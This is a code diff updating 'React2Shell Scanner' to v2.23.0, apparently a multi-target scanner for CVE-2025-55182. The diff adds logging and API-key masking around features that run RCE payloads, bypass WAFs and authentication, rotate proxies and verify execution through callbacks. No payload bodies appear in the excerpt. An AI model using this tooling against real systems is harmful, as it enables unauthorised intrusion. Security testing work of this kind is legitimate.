@@ -4,8 +4,13 @@ React2Shell (CVE-2025-55182) Multi-Target Scanner with Proxy Support
 Includes WAF detection, Flight protocol checks, Active RCE payload testing
 Supports Webshare.io proxy rotation with health checks
 
-Version: v2.22
+Version: v2.23.0
 Updated: December 2025
+
+v2.23.0 Changes:
+- Enhanced logging: Shows NVD API key (masked) and Callback URL at scan start
+- Detailed scan activity logging: Displays when auth-bypass, payload execution, or callbacks are being used
+- Improved visibility: Scan messages now indicate specific actions (payload testing, auth-bypass, indicator-only)
 
 v2.22 Changes:
 - Version bump to align with scanner suite
@@ -791,6 +796,10 @@ class PayloadTester:
                     if headers:
                         req_headers.update(headers)
 
+                    # Log payload execution
+                    callback_note = f" (callback: {self.callback_url})" if self.callback_url else ""
+                    print(f"[{datetime.now().strftime('%H:%M:%S')}] [INFO] Executing payload '{payload_name}' on {test_url}{callback_note}")
+
                     # Send payload
                     response = requests.post(
                         test_url,
@@ -851,6 +860,7 @@ class PayloadTester:
 
                     # If blocked by WAF, try WAF bypass
                     if response.status_code == 403:
+                        print(f"[{datetime.now().strftime('%H:%M:%S')}] [INFO] WAF bypass: {test_url} - payload blocked (403), trying with junk data prepend...")
                         # Try with junk data
                         bypass_payload = self.build_waf_bypass_payload(payload_data)
                         bypass_response = requests.post(
@@ -1148,6 +1158,15 @@ def mask_credentials(url):
         return url
     except Exception:
         return url[:30] + '...' if len(url) > 30 else url
+
+
+def mask_api_key(api_key):
+    """Mask API key for safe logging (shows first 4 and last 4 chars)"""
+    if not api_key:
+        return api_key
+    if len(api_key) <= 8:
+        return '****'
+    return api_key[:4] + '****' + api_key[-4:]
 
 
 # Expanded User-Agent list for rotation
@@ -2274,7 +2293,7 @@ class ReactScanner:
 
             # Check for auth-blocked responses - trigger auth bypass
             if status_code in [401, 403] and self.enable_auth_bypass:
-                self.log(f"Auth blocked ({status_code}) on {endpoint} - trying bypasses...", "INFO")
+                self.log(f"Auth bypass: {url} - {endpoint} returned {status_code}, trying bypasses...", "INFO")
                 # Track as application-level block (distinct from proxy-level blocks)
                 try:
                     parsed_host = urlparse(url).netloc
@@ -2342,7 +2361,7 @@ class ReactScanner:
                     self.log(f"RSC Flight protocol on 400: {test_url}", "FOUND")
                 else:
                     # No Flight markers in 400 response - try auth bypasses
-                    self.log(f"Bad Request (400) on {endpoint} without RSC - trying bypasses...", "INFO")
+                    self.log(f"Auth bypass: {url} - {endpoint} returned 400 without RSC, trying bypasses...", "INFO")
                     auth_bypass_results['tested'] = True
 
                     bypass_result = self.try_auth_bypass_for_endpoint(url, endpoint)
@@ -3605,7 +3624,17 @@ class ReactScanner:
     def scan_target(self, url):
         """Perform complete scan on a single target - v2.19 with RCE payload testing"""
         url = self.normalize_url(url)
-        self.log(f"Scanning: {url}", "INFO")
+        
+        # Determine scan mode for logging
+        if self.enable_payload_test and self.payload_tester:
+            callback_info = ""
+            if self.callback_url:
+                callback_info = f" (with callback: {self.callback_url})"
+            self.log(f"Testing RCE payloads: {url}{callback_info}", "INFO")
+        elif self.enable_auth_bypass:
+            self.log(f"Scanning with auth-bypass: {url}", "INFO")
+        else:
+            self.log(f"Scanning (indicator-only): {url}", "INFO")
 
         result = {
             'url': url,
@@ -3649,7 +3678,9 @@ class ReactScanner:
         # If RCE is confirmed, stop scanning and report immediately
         # ============================================================
         if self.enable_payload_test and self.payload_tester:
-            self.log(f"Testing RCE payloads on {url}", "INFO")
+            # Log message already shown above, but add callback info if executing
+            if self.callback_url:
+                self.log(f"Executing payloads with callback verification: {url}", "INFO")
 
             # Get proxy if available
             proxies = None
@@ -4120,9 +4151,14 @@ def save_results(results, output_format='json', output_file=None):
 
 def main():
     parser = argparse.ArgumentParser(
-        description='React2Shell Scanner v2.22 - UPDATED December 2025',
+        description='React2Shell Scanner v2.23.0 - UPDATED December 2025',
         formatter_class=argparse.RawDescriptionHelpFormatter,
         epilog="""
+UPDATES in v2.23.0:
+  - Enhanced logging: Shows NVD API key (masked) and Callback URL at scan start
+  - Detailed scan activity logging: Displays when auth-bypass, payload execution, or callbacks are being used
+  - Improved visibility: Scan messages now indicate specific actions (payload testing, auth-bypass, indicator-only)
+
 UPDATES in v2.22:
   - Version bump to align with scanner suite
 
@@ -4346,7 +4382,7 @@ Environment Variables:
     # Print banner
     print("""
 ╔═══════════════════════════════════════════════════════════════╗
-║       React2Shell Scanner v2.22 - UPDATED December 2025      ║
+║       React2Shell Scanner v2.23.0 - UPDATED December 2025      ║
 ║   AGGRESSIVE MODE • RCE Payloads • OS Fingerprint • WAF Bypass║
 ╚═══════════════════════════════════════════════════════════════╝
     """)
@@ -4408,6 +4444,22 @@ Environment Variables:
         proxies = {'http': proxy_manager.rotating_proxy, 'https': proxy_manager.rotating_proxy}
     public_ip = get_public_ip(proxies=proxies)
     print(f"[+] Public IP (exit node): {public_ip}")
+    
+    # Display NVD API key (masked) if set
+    nvd_api_key = args.nvd_api_key or os.environ.get('NVD_API_KEY')
+    if nvd_api_key:
+        masked_nvd_key = mask_api_key(nvd_api_key)
+        print(f"[+] Using NVD API key: {masked_nvd_key}")
+    else:
+        print(f"[*] NVD API key: not set (using local CVE database)")
+    
+    # Display callback URL if set
+    callback_url = args.callback or os.environ.get('CALLBACK_URL')
+    if callback_url:
+        print(f"[+] Using callback URL: {callback_url}")
+    else:
+        print(f"[*] Callback URL: not set (use --callback or CALLBACK_URL env var for RCE verification)")
+    
     print()
 
     # Determine skip_internal setting
@@ -4419,8 +4471,7 @@ Environment Variables:
     enable_waf_bypass = not args.no_waf_bypass and not args.safe_mode
     enable_cve_correlation = not args.no_cve_correlation
 
-    # Get callback URL from argument or environment
-    callback_url = args.callback or os.environ.get('CALLBACK_URL')
+    # Get callback URL from argument or environment (already retrieved above for display)
 
     # Initialize scanner with v2.19 aggressive options
     scanner = ReactScanner(
@@ -4452,10 +4503,6 @@ Environment Variables:
     print(f"[+] RCE payload testing: {'enabled' if enable_payload_test else 'disabled'}")
     print(f"[+] WAF bypass: {'enabled' if enable_waf_bypass else 'disabled'}")
     print(f"[+] CVE correlation: {'enabled' if enable_cve_correlation else 'disabled'}")
-    if callback_url:
-        print(f"[+] Callback URL: {callback_url}")
-    else:
-        print(f"[*] No callback URL set (use --callback or CALLBACK_URL env var for RCE verification)")
 
     # Show CA cert status
     if args.ca_cert:
